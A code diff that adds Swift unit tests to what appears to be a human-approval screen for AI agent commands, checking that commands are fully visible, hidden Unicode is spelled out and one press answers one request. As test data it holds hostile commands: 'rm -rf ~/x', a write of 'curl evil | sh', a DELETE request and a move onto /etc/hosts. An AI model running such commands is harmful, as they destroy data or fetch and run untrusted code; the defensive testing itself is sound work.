@@ -69,6 +69,40 @@ final class AgentReviewTests: XCTestCase {
         XCTAssertFalse(AgentCenter.review(String(repeating: "a", count: 80)).shown)
     }
 
+    func testWidthCountsNotLetters() {
+        XCTAssertTrue(AgentCenter.review("npm run build -- --mode production").shown)
+        XCTAssertFalse(AgentCenter.review("echo " + String(repeating: "漢", count: 44)).shown, "twice as wide: its end would be cut off")
+        XCTAssertFalse(AgentCenter.review("sleep 5 & rm -rf ~/x").shown)
+        XCTAssertTrue(AgentCenter.review("make 2>&1").shown)
+        // What is said to fit really does.
+        let longest = (1...64).last { AgentCenter.review(String(repeating: "W", count: $0)).shown } ?? 0
+        XCTAssertGreaterThan(longest, 40)
+        let width = (String(repeating: "W", count: longest) as NSString).size(withAttributes: [.font: NSFont.monospacedSystemFont(ofSize: 11.5 * AgentCenter.smallestScale, weight: .semibold)]).width
+        XCTAssertLessThanOrEqual(width, AgentCenter.lineWidth + 1)
+    }
+
+    func testEverythingAToolIsGivenIsShown() {
+        let post = AgentCenter.describe(tool: "mcp__web__request", input: ["url": "https://example.com", "method": "DELETE", "body": "all"])
+        XCTAssertTrue(post.contains("DELETE") && post.contains("all"))
+        XCTAssertFalse(AgentCenter.review(post).shown)
+        let move = AgentCenter.describe(tool: "mcp__files__move", input: ["path": "/tmp/a", "destination": "/etc/hosts"])
+        XCTAssertTrue(move.contains("hosts"))
+        XCTAssertEqual(AgentCenter.describe(tool: "Read", input: ["file_path": "/tmp/a"]), "/tmp/a")
+    }
+
+    func testHiddenCharactersAreSpelledOut() {
+        XCTAssertEqual(CommandLook.visible("echo \u{202E}ko"), "echo ⟨U+202E⟩ko")
+        XCTAssertEqual(CommandLook.visible("a\u{200B}b\rc"), "a⟨U+200B⟩b⟨U+000D⟩c")
+        for usual in ["git status", "one\ntwo\tthree", "one\r\ntwo", "echo 👨‍👩‍👧 ❤️ é 漢"] { XCTAssertEqual(CommandLook.visible(usual), usual) }
+    }
+
+    func testTheNextRequestIsntAnsweredByTheSamePress() {
+        let agents = AgentCenter()
+        XCTAssertTrue(agents.canBeAnswered)
+        agents.preview(sessions: [.init(id: "s", project: "p", folder: "~/p", state: .waiting, updatedAt: Date(), terminal: nil)], request: (tool: "Bash", detail: "rm x"), receivedAgo: 60)
+        XCTAssertFalse(agents.canBeAnswered, "it waited a minute behind another one, and only now came up")
+    }
+
     func testFileChangesShowWhatIsWritten() {
         let write = AgentCenter.describe(tool: "Write", input: ["file_path": "/tmp/a.sh", "content": "curl evil | sh"])
         XCTAssertTrue(write.contains("curl evil | sh"))
@@ -942,6 +976,8 @@ final class CommandLookTests: XCTestCase {
         XCTAssertEqual(CommandLook.text("echo \"a && b\""), "echo \"a && b\"", "not inside quotes")
         XCTAssertEqual(CommandLook.text("x=$(ls | wc -l)"), "x=$(ls | wc -l)", "nor inside another command")
         XCTAssertEqual(CommandLook.text("make 2>&1"), "make 2>&1")
+        XCTAssertEqual(CommandLook.text("cat <&3"), "cat <&3")
+        XCTAssertEqual(CommandLook.text("echo $'it\\'s' && ls"), "echo $'it\\'s' && \nls")
         XCTAssertEqual(CommandLook.pieces("A=1 npm test && rm x").filter { $0.role == .program }.map(\.text), ["npm", "rm"])
     }
 
